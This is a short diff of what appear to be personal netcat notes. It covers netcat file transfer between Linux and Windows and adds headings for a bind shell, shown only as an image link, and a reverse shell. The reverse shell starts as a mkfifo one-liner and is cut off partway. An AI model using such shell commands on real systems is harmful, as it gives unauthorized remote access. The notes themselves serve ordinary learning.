@@ -175,3 +175,8 @@ nc -l 12345 < for120.txt
 This is typed in windows- nc.exe ip of the other machine port # > for120.txt
 
 Then type dir to see the file
+
+Bind shell- 
+![image](https://user-images.githubusercontent.com/122931092/230503453-08cf8aac-5805-486c-a27d-aef9146c032e.png)
+
+Reverse shell- rm -f /tmp/fifo; mkfifo /tmp/fifo;
